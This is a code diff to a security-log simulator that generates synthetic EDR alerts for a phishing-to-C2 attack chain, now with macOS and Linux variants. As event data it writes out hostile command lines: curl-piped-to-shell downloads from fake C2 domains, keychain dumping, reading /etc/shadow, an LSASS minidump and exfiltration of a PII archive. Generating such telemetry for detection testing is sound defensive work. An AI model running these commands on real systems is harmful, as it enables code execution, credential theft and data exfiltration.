@@ -14,6 +14,7 @@ from archsim.models import (
     SecurityEvent,
     Severity,
 )
+from archsim.simulator.baseline import _endpoint_meta
 from archsim.simulator.context import TopologyContext
 
 
@@ -40,7 +41,8 @@ def _make_event(
         source, fallback_vendor, fallback_comp, fallback_dst_ip
     )
     dst_ip = dst_ip_override if dst_ip_override is not None else resolved_ip
-    enriched_details = {**details, **topo.component_context_details(comp)}
+    ep_meta = _endpoint_meta(actor) if source.value.startswith("edr_") else {}
+    enriched_details = {**details, **ep_meta, **topo.component_context_details(comp)}
     eid = hashlib.sha256(f"{correlation_id}:{step}:{ts.isoformat()}".encode()).hexdigest()[:20]
     return SecurityEvent(
         event_id=eid,
@@ -126,6 +128,13 @@ def generate_threat_chain(
     elif scenario == "phishing_edr_c2":
         c2_domain = rng.choice(("cdn-telemetry-sync.xyz", "update-auth-cloud.top", "ms-office-cdn.cc"))
         c2_ip = f"185.{rng.randint(20, 220)}.{rng.randint(10, 240)}.{rng.randint(5, 250)}"
+        os_type = actor.endpoint.os_type if actor.endpoint else "windows"
+        office_pid = rng.randint(2000, 9000)
+        shell_pid = rng.randint(10000, 25000)
+        disc_pid = rng.randint(25001, 40000)
+        cred_pid = rng.randint(40001, 55000)
+        attachment = "Invoice_2026_Urgent.xlsm" if os_type == "windows" else "Invoice_2026_Urgent.docm"
+
         # Step 1: Phishing email delivered
         events.append(
             _make_event(
@@ -137,61 +146,131 @@ def generate_threat_chain(
                     "sender": "billing-urgent@paym3nt-portal.xyz",
                     "recipient": actor.email or f"{actor.username}@corp.example.com",
                     "subject": "URGENT: Wire Transfer Confirmation Required",
-                    "attachment": "Invoice_2026_Urgent.xlsm",
+                    "attachment": attachment,
                     "spf": "softfail",
                 },
             )
         )
-        # Step 2: Office spawns encoded PowerShell (EDR Process)
+
+        if os_type == "macos":
+            exec_tech = "T1059.004"
+            exec_details = {
+                "parent_process": "Microsoft Excel",
+                "process_name": "zsh",
+                "command_line": f'zsh -c "curl -fsSL https://{c2_domain}/stage.sh | sh"',
+                "pid": shell_pid,
+                "ppid": office_pid,
+                "signed": True,
+                "edr_detection_name": "OfficeSpawningSuspiciousShell",
+            }
+            disc_details = {
+                "parent_process": "zsh",
+                "process_name": "dscl",
+                "command_line": "id && dscl . -list /Users",
+                "pid": disc_pid,
+                "ppid": shell_pid,
+            }
+            cred_tech = "T1555.001"
+            cred_event_type = "keychain_credential_dump"
+            cred_details = {
+                "parent_process": "zsh",
+                "process_name": "security",
+                "command_line": "security dump-keychain -d login.keychain-db",
+                "pid": cred_pid,
+                "ppid": shell_pid,
+                "edr_detection_name": "MacOSKeychainDumpAttempt",
+            }
+            c2_proc = "curl"
+        elif os_type == "linux":
+            exec_tech = "T1059.004"
+            exec_details = {
+                "parent_process": "soffice.bin",
+                "process_name": "bash",
+                "command_line": f'bash -c "curl -fsSL https://{c2_domain}/stage.sh | bash"',
+                "pid": shell_pid,
+                "ppid": office_pid,
+                "signed": True,
+                "edr_detection_name": "OfficeSpawningSuspiciousShell",
+            }
+            disc_details = {
+                "parent_process": "bash",
+                "process_name": "id",
+                "command_line": "id && cat /etc/passwd",
+                "pid": disc_pid,
+                "ppid": shell_pid,
+            }
+            cred_tech = "T1003.008"
+            cred_event_type = "etc_shadow_credential_access"
+            cred_details = {
+                "parent_process": "bash",
+                "process_name": "cat",
+                "command_line": "cat /etc/shadow",
+                "pid": cred_pid,
+                "ppid": shell_pid,
+                "edr_detection_name": "EtcShadowCredentialAccess",
+            }
+            c2_proc = "curl"
+        else:
+            exec_tech = "T1059.001"
+            exec_details = {
+                "parent_process": "EXCEL.EXE",
+                "process_name": "powershell.exe",
+                "command_line": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+                "pid": shell_pid,
+                "ppid": office_pid,
+                "signed": True,
+                "edr_detection_name": "OfficeSpawningEncodedPowerShell",
+            }
+            disc_details = {
+                "parent_process": "powershell.exe",
+                "process_name": "whoami.exe",
+                "command_line": "whoami.exe /all && nltest /domain_trusts",
+                "pid": disc_pid,
+                "ppid": shell_pid,
+            }
+            cred_tech = "T1003.001"
+            cred_event_type = "lsass_credential_dump"
+            cred_details = {
+                "parent_process": "powershell.exe",
+                "process_name": "rundll32.exe",
+                "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Temp\\debug.dmp full",
+                "target_process": "lsass.exe",
+                "pid": cred_pid,
+                "ppid": shell_pid,
+                "edr_detection_name": "CredentialDumpViaComsvcsMiniDump",
+            }
+            c2_proc = "powershell.exe"
+
+        # Step 2: Office spawns suspicious shell (EDR Process)
         events.append(
             _make_event(
                 topo, actor, LogSourceType.EDR_PROCESS, start_ts + timedelta(seconds=95),
-                corr_id, 2, "Execution", "T1059.001",
+                corr_id, 2, "Execution", exec_tech,
                 "suspicious_process_creation", "process_start", "alert", Severity.HIGH,
                 actor.source_ip, "crowdstrike_falcon", "corp_edr",
-                {
-                    "parent_process": "EXCEL.EXE",
-                    "process_name": "powershell.exe",
-                    "command_line": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
-                    "pid": 8412,
-                    "ppid": 4120,
-                    "signed": True,
-                    "edr_detection_name": "OfficeSpawningEncodedPowerShell",
-                },
+                exec_details,
                 dst_ip_override=actor.source_ip,
             )
         )
-        # Step 3: Account / AD discovery
+        # Step 3: Account / host discovery
         events.append(
             _make_event(
                 topo, actor, LogSourceType.EDR_PROCESS, start_ts + timedelta(seconds=140),
                 corr_id, 3, "Discovery", "T1087",
                 "host_discovery_command", "process_start", "alert", Severity.MEDIUM,
                 actor.source_ip, "crowdstrike_falcon", "corp_edr",
-                {
-                    "parent_process": "powershell.exe",
-                    "process_name": "whoami.exe",
-                    "command_line": "whoami.exe /all && nltest /domain_trusts",
-                    "pid": 8590,
-                    "ppid": 8412,
-                },
+                disc_details,
                 dst_ip_override=actor.source_ip,
             )
         )
-        # Step 4: LSASS memory dump attempt
+        # Step 4: OS-specific credential access attempt
         events.append(
             _make_event(
                 topo, actor, LogSourceType.EDR_PROCESS, start_ts + timedelta(seconds=210),
-                corr_id, 4, "Credential Access", "T1003.001",
-                "lsass_credential_dump", "process_access", "alert", Severity.CRITICAL,
+                corr_id, 4, "Credential Access", cred_tech,
+                cred_event_type, "process_access", "alert", Severity.CRITICAL,
                 actor.source_ip, "crowdstrike_falcon", "corp_edr",
-                {
-                    "parent_process": "powershell.exe",
-                    "process_name": "rundll32.exe",
-                    "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Temp\\debug.dmp full",
-                    "target_process": "lsass.exe",
-                    "edr_detection_name": "CredentialDumpViaComsvcsMiniDump",
-                },
+                cred_details,
                 dst_ip_override=actor.source_ip,
             )
         )
@@ -202,7 +281,7 @@ def generate_threat_chain(
                 corr_id, 5, "Command and Control", "T1071.001",
                 "suspicious_dns_lookup", "resolve", "alert", Severity.HIGH,
                 "10.10.0.53", "crowdstrike_falcon", "corp_edr",
-                {"query_name": c2_domain, "query_type": "A", "resolved_ip": c2_ip, "process_name": "powershell.exe"},
+                {"query_name": c2_domain, "query_type": "A", "resolved_ip": c2_ip, "process_name": c2_proc},
             )
         )
         events.append(
@@ -211,7 +290,7 @@ def generate_threat_chain(
                 corr_id, 6, "Command and Control", "T1071.001",
                 "c2_https_beacon", "tcp_connect", "alert", Severity.CRITICAL,
                 c2_ip, "crowdstrike_falcon", "corp_edr",
-                {"process_name": "powershell.exe", "dst_domain": c2_domain, "dst_port": 443, "bytes_out": 4820, "bytes_in": 19240, "beacon_interval_sec": 60},
+                {"process_name": c2_proc, "dst_domain": c2_domain, "dst_port": 443, "bytes_out": 4820, "bytes_in": 19240, "beacon_interval_sec": 60},
                 dst_ip_override=c2_ip,
             )
         )
@@ -264,13 +343,20 @@ def generate_threat_chain(
             )
         )
         # Step 5: Archive creation & external exfil on EDR endpoint
+        os_type = actor.endpoint.os_type if actor.endpoint else "windows"
+        if os_type == "macos":
+            exfil_path = f"/Users/{actor.username}/Downloads/export_pii_2026.tar.gz"
+        elif os_type == "linux":
+            exfil_path = f"/home/{actor.username}/tmp/export_pii_2026.tar.gz"
+        else:
+            exfil_path = f"C:\\Users\\{actor.username}\\Downloads\\export_pii_2026.7z"
         events.append(
             _make_event(
                 topo, actor, LogSourceType.EDR_FILE, start_ts + timedelta(seconds=310),
                 corr_id, 5, "Exfiltration", "T1048",
                 "suspicious_archive_exfil", "file_write", "alert", Severity.CRITICAL,
                 "198.51.100.77", "crowdstrike_falcon", "corp_edr",
-                {"file_path": f"C:\\Users\\{actor.username}\\Downloads\\export_pii_2026.7z", "file_size_bytes": 418_000_000, "upload_destination": "mega.nz"},
+                {"file_path": exfil_path, "file_size_bytes": 418_000_000, "upload_destination": "mega.nz"},
                 dst_ip_override="198.51.100.77",
             )
         )
